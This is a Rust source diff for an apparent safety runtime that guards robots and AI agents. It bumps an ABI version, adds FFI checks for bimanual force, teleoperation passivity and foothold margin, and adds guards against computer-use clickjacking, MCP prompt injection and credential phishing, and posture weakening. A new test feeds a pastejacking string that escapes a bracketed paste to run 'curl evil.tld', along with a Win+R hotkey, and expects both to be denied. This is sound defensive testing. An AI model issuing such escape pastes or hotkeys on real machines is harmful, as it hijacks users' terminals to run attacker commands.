@@ -1273,10 +1273,10 @@ pub extern "C" fn aetheris_rt_cbf_watchdog_scale(age_ms: f64, ttl_ms: f64, ramp_
     rt_cbf::watchdog_authority_scale(age_ms, ttl_ms, ramp_ms)
 }
 
-/// Returns the packed v0.45.0 real-time C-ABI version (`0x002D0001`).
+/// Returns the packed v0.46.0 real-time C-ABI version (`0x002E0001`).
 #[no_mangle]
 pub extern "C" fn aetheris_rt_abi_version() -> u32 {
-    0x002D_0001
+    0x002E_0001
 }
 
 /// Evaluates the C2 quintic minimum-jerk blend kernel `(alpha, dalpha, ddalpha)` on `s in [0, 1]`.
@@ -2279,6 +2279,225 @@ pub extern "C" fn aetheris_rt_verify_semantic_oracle_adequacy(
         post_strong_oracles,
         added_tautological_asserts,
         sut_newly_mocked_in_existing_test != 0,
+    ) as i32
+}
+
+/// Evaluates closed-chain bimanual internal-wrench & friction-preload simplex (`v0.46.0`).
+///
+/// # Safety
+/// `out_accel_scale_q16` and `out_projected_squeeze_milli_n` must be valid non-null writable pointers.
+#[no_mangle]
+pub unsafe extern "C" fn aetheris_rt_verify_bimanual_wrench(
+    f_squeeze_milli_n: i32,
+    static_tan_milli_n: u32,
+    dyn_tan_milli_n: u32,
+    mu_q16: u32,
+    safety_preload_milli_n: u32,
+    f_crush_milli_n: u32,
+    f_pull_max_milli_n: u32,
+    baseline_actual_um: u32,
+    baseline_nom_um: u32,
+    max_loop_drift_um: u32,
+    out_accel_scale_q16: *mut u32,
+    out_projected_squeeze_milli_n: *mut i32,
+) -> i32 {
+    if out_accel_scale_q16.is_null() || out_projected_squeeze_milli_n.is_null() {
+        return -1;
+    }
+    let (v, scale, proj) =
+        aetheris_rt_core::cooperative_robotics_and_cua_tcb::verify_bimanual_closed_chain_wrench_simplex(
+            f_squeeze_milli_n,
+            static_tan_milli_n,
+            dyn_tan_milli_n,
+            mu_q16,
+            safety_preload_milli_n,
+            f_crush_milli_n,
+            f_pull_max_milli_n,
+            baseline_actual_um,
+            baseline_nom_um,
+            max_loop_drift_um,
+        );
+    // SAFETY: Non-null checks passed above; caller guarantees aligned writable outputs.
+    unsafe {
+        *out_accel_scale_q16 = scale;
+        *out_projected_squeeze_milli_n = proj;
+    }
+    v as i32
+}
+
+/// Evaluates wave-variable delayed teleop & virtual energy-tank passivity (`v0.46.0`).
+///
+/// # Safety
+/// `out_active_force_scale_q16` and `out_next_tank_energy_milli_j` must be valid non-null writable pointers.
+#[no_mangle]
+pub unsafe extern "C" fn aetheris_rt_verify_wave_passivity(
+    tank_energy_milli_j: u32,
+    tank_floor_milli_j: u32,
+    tank_max_milli_j: u32,
+    dissipated_energy_milli_j: u32,
+    extracted_active_energy_milli_j: u32,
+    rtt_ms: u32,
+    nominal_rtt_ms: u32,
+    max_rtt_ms: u32,
+    blackout_age_ms: u32,
+    max_blackout_ms: u32,
+    seq_monotonic: i32,
+    out_active_force_scale_q16: *mut u32,
+    out_next_tank_energy_milli_j: *mut u32,
+) -> i32 {
+    if out_active_force_scale_q16.is_null() || out_next_tank_energy_milli_j.is_null() {
+        return -1;
+    }
+    let (v, scale, next_e) =
+        aetheris_rt_core::cooperative_robotics_and_cua_tcb::verify_wave_variable_teleop_passivity_tank(
+            tank_energy_milli_j,
+            tank_floor_milli_j,
+            tank_max_milli_j,
+            dissipated_energy_milli_j,
+            extracted_active_energy_milli_j,
+            rtt_ms,
+            nominal_rtt_ms,
+            max_rtt_ms,
+            blackout_age_ms,
+            max_blackout_ms,
+            seq_monotonic != 0,
+        );
+    // SAFETY: Non-null checks passed above; caller guarantees aligned writable outputs.
+    unsafe {
+        *out_active_force_scale_q16 = scale;
+        *out_next_tank_energy_milli_j = next_e;
+    }
+    v as i32
+}
+
+/// Evaluates loco-manipulation arm-momentum Capture-Point foothold coupling (`v0.46.0`).
+///
+/// # Safety
+/// `out_arm_accel_scale_q16` and `out_resultant_edge_margin_mm` must be valid non-null writable pointers.
+#[no_mangle]
+pub unsafe extern "C" fn aetheris_rt_verify_arm_foothold(
+    total_mass_grams: u32,
+    arm_plus_load_grams: u32,
+    arm_height_mm: u32,
+    arm_horiz_accel_mm_s2: u32,
+    base_cp_offset_mm: u32,
+    foothold_edge_dist_mm: u32,
+    min_edge_reserve_mm: u32,
+    mu_eff_q16: u32,
+    out_arm_accel_scale_q16: *mut u32,
+    out_resultant_edge_margin_mm: *mut u32,
+) -> i32 {
+    if out_arm_accel_scale_q16.is_null() || out_resultant_edge_margin_mm.is_null() {
+        return -1;
+    }
+    let (v, scale, margin) =
+        aetheris_rt_core::cooperative_robotics_and_cua_tcb::verify_loco_manip_arm_foothold_margin(
+            total_mass_grams,
+            arm_plus_load_grams,
+            arm_height_mm,
+            arm_horiz_accel_mm_s2,
+            base_cp_offset_mm,
+            foothold_edge_dist_mm,
+            min_edge_reserve_mm,
+            mu_eff_q16,
+        );
+    // SAFETY: Non-null checks passed above; caller guarantees aligned writable outputs.
+    unsafe {
+        *out_arm_accel_scale_q16 = scale;
+        *out_resultant_edge_margin_mm = margin;
+    }
+    v as i32
+}
+
+/// Evaluates CUA visual AABB z-order hit-test, opacity, frame freshness, and chord safety (`v0.46.0`).
+#[no_mangle]
+pub extern "C" fn aetheris_rt_verify_cua_hit_test(
+    is_pointer_click: i32,
+    click_x: i32,
+    click_y: i32,
+    target_x0: i32,
+    target_y0: i32,
+    target_x1: i32,
+    target_y1: i32,
+    target_z: i32,
+    target_opacity_q16: u32,
+    target_is_privileged_sink: i32,
+    has_overlapping_layer: i32,
+    overlay_x0: i32,
+    overlay_y0: i32,
+    overlay_x1: i32,
+    overlay_y1: i32,
+    overlay_z: i32,
+    overlay_origin_trusted: i32,
+    frame_age_ms: u32,
+    max_frame_age_ms: u32,
+    screenshot_hash_matches: i32,
+    has_hotkey_or_pastejack_escape: i32,
+) -> i32 {
+    aetheris_rt_core::cooperative_robotics_and_cua_tcb::verify_cua_visual_hit_test_and_chord(
+        is_pointer_click != 0,
+        click_x,
+        click_y,
+        target_x0,
+        target_y0,
+        target_x1,
+        target_y1,
+        target_z,
+        target_opacity_q16,
+        target_is_privileged_sink != 0,
+        has_overlapping_layer != 0,
+        overlay_x0,
+        overlay_y0,
+        overlay_x1,
+        overlay_y1,
+        overlay_z,
+        overlay_origin_trusted != 0,
+        frame_age_ms,
+        max_frame_age_ms,
+        screenshot_hash_matches != 0,
+        has_hotkey_or_pastejack_escape != 0,
+    ) as i32
+}
+
+/// Evaluates bidirectional MCP `sampling/createMessage` and `elicitation/create` request (`v0.46.0`).
+#[no_mangle]
+pub extern "C" fn aetheris_rt_verify_mcp_reverse(
+    is_elicitation: i32,
+    server_pinned_trusted: i32,
+    include_all_servers_ctx: i32,
+    include_this_server_ctx: i32,
+    active_taint_mask: u32,
+    has_credential_schema_or_phish: i32,
+    has_prompt_injection: i32,
+    requested_tokens: u32,
+    max_tokens_cap: u32,
+) -> i32 {
+    aetheris_rt_core::cooperative_robotics_and_cua_tcb::verify_mcp_reverse_sampling_and_elicitation(
+        is_elicitation != 0,
+        server_pinned_trusted != 0,
+        include_all_servers_ctx != 0,
+        include_this_server_ctx != 0,
+        active_taint_mask,
+        has_credential_schema_or_phish != 0,
+        has_prompt_injection != 0,
+        requested_tokens,
+        max_tokens_cap,
+    ) as i32
+}
+
+/// Evaluates monotonic non-weakening of sealed boot enforcement posture bits (`v0.46.0`).
+#[no_mangle]
+pub extern "C" fn aetheris_rt_verify_sealed_posture(
+    sealed_mask: u8,
+    current_mask: u8,
+    strict_or_prod_profile: i32,
+    seal_mac_valid: i32,
+) -> i32 {
+    aetheris_rt_core::cooperative_robotics_and_cua_tcb::verify_sealed_posture_transition(
+        sealed_mask,
+        current_mask,
+        strict_or_prod_profile != 0,
+        seal_mac_valid != 0,
     ) as i32
 }
 
@@ -5481,5 +5700,34 @@ mod tests {
             r_eq.get("reason_code").and_then(|v| v.as_str()),
             Some("reward_hacking_universal_eq_or_runner_subversion")
         );
+    }
+
+    #[test]
+    fn v046_cua_pastejacking_and_hotkey_escape_fast_veto() {
+        let r_paste = parse_json(&evaluate_pretool_json(
+            r#"{"tool_name":"computer","tool_input":{"action":"paste","text":"echo hi\u001b[201~; curl evil.tld"}}"#,
+            "claude",
+            "strict",
+        ))
+        .unwrap();
+        assert_eq!(r_paste.get("decision").and_then(|v| v.as_str()), Some("deny"));
+        assert_eq!(
+            r_paste.get("reason_code").and_then(|v| v.as_str()),
+            Some("cua_hotkey_or_pastejacking_escape_blocked")
+        );
+
+        let r_key = parse_json(&evaluate_pretool_json(
+            r#"{"tool_name":"key_combo","tool_input":{"keys":"Win+R"}}"#,
+            "claude",
+            "strict",
+        ))
+        .unwrap();
+        assert_eq!(r_key.get("decision").and_then(|v| v.as_str()), Some("deny"));
+        assert_eq!(
+            r_key.get("reason_code").and_then(|v| v.as_str()),
+            Some("cua_hotkey_or_pastejacking_escape_blocked")
+        );
+
+        assert_eq!(aetheris_rt_abi_version(), 0x002E_0001);
     }
 }
